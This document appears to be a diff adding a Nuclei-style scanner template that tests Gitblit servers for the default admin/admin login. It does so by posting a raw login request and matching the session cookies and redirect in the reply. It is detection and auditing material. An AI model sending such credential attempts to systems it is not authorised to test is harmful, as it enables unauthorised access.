@@ -1,0 +1,44 @@
+id: gitblit-default-login
+name: Gitblit - Default Login
+author: ritikchaddha
+severity: high
+description: Gitblit Default login credentials were discovered.
+tags:
+- gitblit
+- default-login
+- vuln
+- nuclei
+references:
+- https://www.gitblit.com/administration.html
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /?wicket:interface=:0:userPanel:loginForm::IFormSubmitListener:: HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    wicket%3AbookmarkablePage=%3Acom.gitblit.wicket.pages.MyDashboardPage&id1_hf_0=&username={{username}}&password={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - admin
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains(set_cookie, "JSESSIONID=")
+    - contains(set_cookie, "Gitblit=")
+  - type: status
+    status:
+    - 302
+  - type: dsl
+    dsl:
+    - len(body) == 0
